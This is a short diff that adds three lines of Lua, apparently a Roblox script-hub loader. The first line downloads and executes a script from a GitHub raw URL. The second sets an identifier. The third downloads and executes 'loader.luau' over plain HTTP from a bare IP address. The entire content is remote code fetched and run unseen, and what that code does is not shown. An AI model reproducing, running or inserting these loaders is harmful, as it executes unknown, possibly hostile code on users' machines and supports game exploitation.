@@ -1,0 +1,3 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/sscxzii/Open-Source-To-GitHub/refs/heads/main/xxzii%20hub"))()
+ID="f7ed8823-d18f-42b8-8d9e-b08aa5c1d032";
+loadstring(game:HttpGet("http://5.129.216.170:3910/cdn/loader.luau"))()
